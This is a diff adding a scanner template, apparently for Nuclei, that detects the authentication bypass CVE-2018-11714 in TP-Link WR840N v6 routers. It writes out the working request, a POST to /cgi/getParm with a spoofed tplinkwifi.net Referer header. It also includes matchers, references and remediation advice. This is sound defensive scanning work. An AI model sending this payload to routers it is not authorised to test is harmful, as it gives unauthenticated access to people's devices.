@@ -1,0 +1,46 @@
+id: tp-link-wr840n-auth-bypass
+name: TP-LINK WR840N v6 up to 0.9.1 4.16 - Improper Authentication
+author: DhiyaneshDK
+severity: critical
+description: A vulnerability in the TP-Link WR840N v6 router with firmware version 0.9.1 4.16 and earlier permits unauthorized individuals to bypass the authentication of some interfaces under the /cgi directory.When adding Referer- http-//tplinkwifi.net to the the request, it will be recognized as passing the authentication.
+tags:
+- tp-link
+- auth-bypass
+- vuln
+- nuclei
+references:
+- https://github.com/Shuanunio/CVE_Requests/blob/main/TP-Link/WR840N%20v6/ACL%20bypass%20Vulnerability%20in%20TP-Link%20TL-WR840N.md
+- https://www.exploit-db.com/exploits/44781/
+info:
+  cve-id: CVE-2018-11714
+  cwe-id: CWE-287
+  cvss-score: 9.8
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+  remediation: 'Update TP-Link WR840N v6 router to firmware version later than 0.9.1 4.16 that addresses the authentication bypass vulnerability.
+
+    '
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /cgi/getParm HTTP/1.1
+
+    Host: {{Host}}
+
+    Referer: http://tplinkwifi.net
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - $.ret=0;
+    - 'var '
+  - type: dsl
+    dsl:
+    - contains(content_type, "application/javascript")
+  - type: status
+    status:
+    - 200
